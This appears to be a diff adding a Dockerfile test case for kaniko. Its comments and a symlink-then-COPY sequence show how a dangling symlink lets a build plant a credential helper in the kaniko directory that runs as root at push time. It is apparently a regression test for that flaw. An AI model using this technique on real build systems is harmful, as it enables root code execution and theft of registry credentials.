@@ -1,0 +1,7 @@
+ARG IMAGE_REPO
+FROM ${IMAGE_REPO}busybox
+
+# mz1764: on v1.29.3 COPY to a dangling symlink creates its target, even in the kaniko directory.
+# A credential helper planted this way runs as root when kaniko pushes.
+RUN mkdir /app && ln -s /kaniko/docker-credential-planted /app/helper
+COPY context/foo /app/helper
